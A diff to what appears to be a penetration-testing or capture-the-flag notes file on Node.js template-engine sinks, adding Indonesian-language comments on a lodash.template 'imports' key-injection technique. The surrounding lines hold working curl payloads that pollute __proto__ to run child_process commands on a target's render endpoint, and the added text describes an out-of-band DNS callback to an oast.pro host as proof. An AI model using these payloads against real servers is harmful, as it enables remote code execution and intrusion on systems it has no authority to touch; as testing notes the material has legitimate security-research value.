@@ -113,6 +113,15 @@ curl -s -X POST https://$TARGET/api/render \
   -H "Content-Type: application/json" \
   -d '{"__proto__": {"sourceURL": "\nreturn process.mainModule.require(\"child_process\").execSync(\"id\").toString()//"}}'
 
+# Sink 2b: lodash.template `imports` KEY injection (tanpa pollution; "Gap", 0xL4ugh v5)
+# lodash membangun Function(importsKeys, source).apply(undefined, importsValues).
+# Kunci JSON berisi koma = beberapa parameter; parameter tanpa nilai memicu ES6 default param.
+#   {"imports": {"_": "pinned", "unused, x = <expr>": "val"}}
+#   → function(_, unused, x = <expr>) dipanggil dengan 2 nilai → x undefined → <expr> jalan.
+# Sinyal: endpoint render yang meneruskan options/imports dari body ke _.template.
+# Bukti non-destruktif: <expr> = callback OOB, mis. require("dns").lookup("<id>.oast.pro",()=>{})
+# Pola umum: nama key/kolom dari user masuk ke Function()/new Function/vm sebagai identifier.
+
 # Sink 3: ejs template options pollution
 # If EJS is used for rendering, pollute the `opts.escapeXML` or `opts.outputFunctionName`
 curl -s -X POST https://$TARGET/api/template \
